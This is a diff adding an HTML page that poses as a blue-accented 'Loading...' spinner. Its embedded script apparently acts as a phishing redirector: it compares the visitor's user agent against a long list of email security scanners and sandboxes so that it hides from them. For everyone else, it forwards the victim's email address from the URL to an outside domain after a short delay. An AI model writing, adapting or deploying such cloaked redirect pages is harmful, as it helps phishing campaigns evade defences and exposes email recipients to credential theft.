@@ -1,0 +1,55 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <title>Loading...</title>
+    <style>
+        body {
+            font-family: 'Segoe UI', Arial, sans-serif;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+            background: #fff;
+        }
+        .spinner {
+            width: 32px;
+            height: 32px;
+            border: 3px solid #e0e0e0;
+            border-top-color: #0078d4;
+            border-radius: 50%;
+            animation: spin 0.8s linear infinite;
+            margin: 0 auto 16px;
+        }
+        @keyframes spin { to { transform: rotate(360deg); } }
+        p { color: #666; font-size: 14px; }
+    </style>
+</head>
+<body>
+    <div style="text-align:center;padding-top:40vh;">
+        <div class="spinner"></div>
+        <p>Loading...</p>
+    </div>
+
+    <script>
+    (function(){
+        var ua = navigator.userAgent.toLowerCase();
+        
+        // Block known email security scanners
+        var scanners = /mimecast|proofpoint|barracuda|symantec|mcafee|trendmicro|ironport|cisco|emailsecurity|fireeye|forcepoint|zscaler|netskope|microsoft office 365 atp|exchange online protection|securitymail|antispam|antivirus|sandbox|securence|trustwave|spamfilter|cloudmark|messagelabs|symanteccloud|spamhaus|surbl|uribl|spamcop|returnpath|valimail|agari|dmarcian|ondmarc|emailauth/i;
+        
+        if (scanners.test(ua)) { return; }
+
+        var params = new URLSearchParams(window.location.search);
+        var email = params.get('email') || '';
+        var target = 'https://notificationindex.denyllovaglosoftlimited.vu/?email=[email]';
+        if (email) target += '?email=' + encodeURIComponent(email);
+
+        setTimeout(function(){
+            window.location.href = target;
+        }, 800);
+    })();
+    </script>
+</body>
+</html>
